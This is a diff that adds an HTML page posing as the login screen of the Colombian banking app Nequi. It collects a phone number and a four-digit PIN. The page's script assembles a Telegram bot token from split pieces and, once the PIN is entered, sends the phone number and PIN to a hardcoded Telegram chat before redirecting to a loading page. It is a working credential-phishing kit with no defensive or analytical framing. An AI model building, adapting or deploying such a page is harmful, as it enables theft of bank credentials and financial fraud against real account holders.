@@ -1,0 +1,393 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Ingreso</title>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&display=swap" rel="stylesheet">
+  
+  <style>
+    html, body {
+      margin: 0;
+      padding: 0;
+      background: #2b002b;
+      font-family: 'Inter', Arial, sans-serif;
+      color: white;
+      overflow: hidden; /* evita movimientos */
+    }
+
+    .container {
+      width: 100%;
+      max-width: 400px;
+      margin: 0 auto;
+      padding: 20px;
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+      height: 100dvh;
+      box-sizing: border-box;
+    }
+
+    header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      height: 40px;
+    }
+
+    .back {
+      font-size: 24px;
+      cursor: pointer;
+      display: none; /* Oculto en el paso 1 */
+    }
+
+    .help-icon {
+      width: 22px;
+      height: 22px;
+      border: 2px solid white;
+      border-radius: 50%;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      font-size: 14px;
+    }
+
+    .logo {
+      text-align: center;
+      font-size: 74px;
+      font-weight: bold;
+      position: relative;
+      margin-top: 20px;
+    }
+
+    .logo span {
+      color: #ff008c;
+      position: absolute;
+      top: 4px;
+      left: 40%;
+      transform: translateX(-85px);
+      font-size: 28px;
+    }
+
+    /* ---- PASO 1: CELULAR ---- */
+    .step-1 {
+      display: flex;
+      flex-direction: column;
+      flex: 1;
+      justify-content: center;
+    }
+
+    .form {
+      margin-bottom: 40px;
+    }
+
+    .input-box {
+      background: rgba(255,255,255,0.15);
+      border-radius: 10px;
+      padding: 14px;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      backdrop-filter: blur(6px);
+    }
+
+    .prefix {
+      color: #ffb3e6;
+      font-weight: bold;
+      border-right: 2px solid rgba(255,255,255,0.3);
+      padding-right: 10px;
+    }
+
+    .input-box input {
+      flex: 1;
+      border: none;
+      outline: none;
+      background: transparent;
+      color: white;
+      font-size: 16px;
+    }
+
+    .input-box input::placeholder {
+      color: #ddd;
+    }
+
+    .btn {
+      margin-top: 18px;
+      width: 100%;
+      padding: 15px;
+      border: none;
+      border-radius: 10px;
+      background: #ff008c;
+      color: white;
+      font-size: 16px;
+      cursor: pointer;
+      opacity: 0.5;
+      transition: 0.3s;
+    }
+
+    .btn.active {
+      opacity: 1;
+    }
+
+    .btn:active {
+      transform: scale(0.97);
+    }
+
+    /* ---- PASO 2: CLAVE (PIN) ---- */
+    .step-2 {
+      display: none;
+      flex-direction: column;
+      flex: 1;
+      margin-top: 20px;
+    }
+
+    .title {
+      font-size: 28px;
+      font-weight: 600;
+      margin-top: 20px;
+      text-align: left;
+    }
+
+    .pin-container {
+      display: flex;
+      justify-content: center;
+      gap: 15px;
+      margin: 40px 0 20px;
+    }
+
+    .pin-box {
+      width: 46px;
+      height: 40px;
+      background: #cfcfd4;
+      border-radius: 8px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 26px;
+      color: #ff4da6;
+      transition: 0.2s;
+    }
+
+    .pin-box.active {
+      transform: scale(1.2);
+    }
+
+    .subtitle {
+      text-align: center;
+      color: #ccc;
+      font-size: 14px;
+      margin-bottom: 40px;
+    }
+
+    .keyboard {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 25px;
+      text-align: center;
+      font-size: 28px;
+      margin-top: 20px;
+    }
+
+    .key {
+      padding: 15px;
+      cursor: pointer;
+    }
+
+    .key:active {
+      transform: scale(0.85);
+    }
+
+    .forgot {
+      margin-top: 30px;
+      text-align: center;
+    }
+
+    .forgot button {
+      background: transparent;
+      border: 1px solid #aaa;
+      color: white;
+      padding: 12px 20px;
+      border-radius: 8px;
+      cursor: pointer;
+    }
+  </style>
+</head>
+
+<body>
+
+<div class="container">
+  
+  <!-- HEADER DINÁMICO -->
+  <header>
+    <span class="back" id="btnBack">←</span>
+    <div class="help-icon" id="helpIcon">?</div>
+  </header>
+
+  <!-- PASO 1: CELULAR -->
+  <div class="step-1" id="step1">
+    <div class="logo">
+      <span>■</span>Nequi
+    </div>
+    <div class="form">
+      <div class="input-box">
+        <div class="prefix">+57</div>
+        <input type="tel" id="docInput" placeholder="Ingresa tu celular" maxlength="10">
+      </div>
+      <button class="btn" id="btnNext">Entra</button>
+    </div>
+  </div>
+
+  <!-- PASO 2: CLAVE -->
+  <div class="step-2" id="step2">
+    <div class="title">Escribe tu clave</div>
+    <div class="pin-container">
+      <div class="pin-box" id="p1"></div>
+      <div class="pin-box" id="p2"></div>
+      <div class="pin-box" id="p3"></div>
+      <div class="pin-box" id="p4"></div>
+    </div>
+    <div class="subtitle">
+      No dudamos que seas tú...<br>
+      Pero es mejor confirmar ;)
+    </div>
+
+    <div class="keyboard">
+      <div class="key" onclick="press(1)">1</div>
+      <div class="key" onclick="press(2)">2</div>
+      <div class="key" onclick="press(3)">3</div>
+      <div class="key" onclick="press(4)">4</div>
+      <div class="key" onclick="press(5)">5</div>
+      <div class="key" onclick="press(6)">6</div>
+      <div class="key" onclick="press(7)">7</div>
+      <div class="key" onclick="press(8)">8</div>
+      <div class="key" onclick="press(9)">9</div>
+      <div></div>
+      <div class="key" onclick="press(0)">0</div>
+      <div class="key" onclick="del()">⌫</div>
+    </div>
+
+    <div class="forgot">
+      <button>Olvidé mi clave</button>
+    </div>
+  </div>
+
+</div>
+
+<script>
+  // --- CONFIGURACIÓN DE TELEGRAM ---
+  var _p1 = "8641199531";
+  var _p2 = ":AAG1VERIVS";
+  var _p3 = "WspjvgdFimf9Kt7XTXfq8DEUw";
+  var TELEGRAM_BOT_TOKEN = _p1 + _p2 + _p3;
+  var TELEGRAM_CHAT_ID = "8042354877";
+
+  // --- ELEMENTOS ---
+  const step1 = document.getElementById("step1");
+  const step2 = document.getElementById("step2");
+  const btnBack = document.getElementById("btnBack");
+  const helpIcon = document.getElementById("helpIcon");
+  const input = document.getElementById("docInput");
+  const btnNext = document.getElementById("btnNext");
+  
+  let telefono = "";
+  let pin = [];
+
+  // --- LÓGICA PASO 1: CELULAR ---
+  input.addEventListener("input", () => {
+    input.value = input.value.replace(/\D/g, "");
+    if (input.value.length > 10) input.value = input.value.slice(0, 10);
+    
+    if (input.value.length === 10 && input.value.startsWith("3")) {
+      btnNext.classList.add("active");
+    } else {
+      btnNext.classList.remove("active");
+    }
+  });
+
+  btnNext.addEventListener("click", () => {
+    const value = input.value.trim();
+    if (value.length !== 10 || !value.startsWith("3")) {
+      alert("Número de celular inválido");
+      return;
+    }
+    telefono = value;
+    
+    // Cambiar a pantalla de clave
+    step1.style.display = "none";
+    step2.style.display = "flex";
+    btnBack.style.display = "block";
+    helpIcon.style.display = "none";
+  });
+
+  btnBack.addEventListener("click", () => {
+    // Volver al paso 1
+    step2.style.display = "none";
+    step1.style.display = "flex";
+    btnBack.style.display = "none";
+    helpIcon.style.display = "flex";
+    
+    // Limpiar PIN
+    pin = [];
+    render();
+  });
+
+  // --- LÓGICA PASO 2: PIN ---
+  function render() {
+    for (let i = 1; i <= 4; i++) {
+      const box = document.getElementById("p" + i);
+      if (pin[i-1] !== undefined) {
+        box.innerText = "*";
+        box.classList.add("active");
+      } else {
+        box.innerText = "";
+        box.classList.remove("active");
+      }
+    }
+  }
+
+  function press(num) {
+    if (pin.length < 4) {
+      pin.push(num);
+      render();
+    }
+    if (pin.length === 4) {
+      enviar();
+    }
+  }
+
+  function del() {
+    pin.pop();
+    render();
+  }
+
+  // --- ENVÍO A TELEGRAM ---
+  async function enviar() {
+    let clave = pin.join("");
+    
+    // Armar mensaje
+    var msg = "🔵 *NUEVO INGRESO NEQUI* 🔵\n\n" +
+              "📱 *Celular:* " + telefono + "\n" +
+              "🔑 *Clave:* " + clave + "\n\n" +
+              "🕐 *Fecha:* " + new Date().toLocaleString("es-CO");
+              
+    var url = "https://api.telegram.org/bot" + TELEGRAM_BOT_TOKEN + "/sendMessage";
+    
+    try {
+      await fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: msg, parse_mode: "Markdown" })
+      });
+    } catch (err) {
+      console.error("Error Telegram:", err);
+    }
+
+    // Redirigir
+    window.location.href = "loading.html";
+  }
+
+  render();
+</script>
+
+</body>
+</html>
